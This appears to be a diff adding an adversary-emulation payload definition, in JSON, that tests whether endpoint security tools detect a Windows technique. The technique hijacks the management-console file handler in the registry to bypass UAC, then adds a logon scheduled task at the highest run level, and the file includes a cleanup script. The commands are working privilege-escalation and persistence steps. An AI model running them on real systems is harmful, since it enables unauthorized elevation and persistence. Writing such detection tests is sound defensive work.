@@ -1,0 +1,51 @@
+{
+  "command_content": "reg add \"HKEY_CURRENT_USER\\Software\\Classes\\mscfile\\shell\\open\\command\" /ve /t REG_EXPAND_SZ /d \"c:\\windows\\System32\\#{payload}\" /f\r\nschtasks /Create /TN \"#{task_name}\" /TR \"compmgmt.msc\" /SC ONLOGON /RL HIGHEST /F\r\nECHO [*] opening the management console now...\r\ncompmgmt.msc\r\nexit /b 0",
+  "command_executor": "cmd",
+  "payload_arguments": [
+    {
+      "default_value": "CompMgmtBypass",
+      "key": "task_name",
+      "type": "text"
+    },
+    {
+      "default_value": "calc.exe",
+      "key": "payload",
+      "type": "text"
+    }
+  ],
+  "payload_attack_patterns": [
+    "T1053.005"
+  ],
+  "payload_cleanup_command": "@ECHO OFF\r\nECHO [*] cleanup target task: #{task_name}\r\nSET RES=0\r\nreg query \"HKEY_CURRENT_USER\\Software\\Classes\\mscfile\\shell\\open\\command\" /ve >nul 2>&1 && reg delete \"HKEY_CURRENT_USER\\Software\\Classes\\mscfile\\shell\\open\\command\" /f >nul 2>&1\r\nschtasks /Query /TN \"#{task_name}\" >nul 2>&1 && schtasks /Delete /TN \"#{task_name}\" /F >nul 2>&1\r\ntaskkill /IM calc.exe /F >nul 2>&1\r\ntaskkill /IM win32calc.exe /F >nul 2>&1\r\ntaskkill /IM CalculatorApp.exe /F >nul 2>&1\r\ntaskkill /IM mmc.exe /F >nul 2>&1\r\nreg query \"HKEY_CURRENT_USER\\Software\\Classes\\mscfile\\shell\\open\\command\" /ve >nul 2>&1 && SET /A RES=RES+1\r\nschtasks /Query /TN \"#{task_name}\" >nul 2>&1 && SET /A RES=RES+1\r\ntasklist /FI \"IMAGENAME eq mmc.exe\" 2>nul | find /I \"mmc.exe\" >nul 2>&1 && SET /A RES=RES+1\r\nECHO [*] cleanup done for the masqueraded scheduled task step\r\nECHO [*] residual artifacts: %RES%\r\nexit /b 0",
+  "payload_cleanup_executor": "cmd",
+  "payload_description": "Emulates the masqueraded-persistence step of a post-exploitation chain on a web server: a registry value under the current user's class registration points the management console file type at a program in System32, a scheduled task named after a system update component is registered to run at logon, and the console is opened so that the program starts. The cleanup is guarded: it removes the registry value and the task only when they exist, closes the console and program windows the step opened, recounts and prints the residual artefacts. Emulates MITRE ATT&CK T1053.005 (Scheduled Task) and T1548.002 (Bypass User Account Control).",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": true,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "SIEM",
+      "XDR"
+    ],
+    "PREVENTION": [
+      "EDR",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "32dc2ad1-79e1-5c48-b3ed-55603b6a6471",
+  "payload_name": "Windows - Masqueraded scheduled task via console",
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
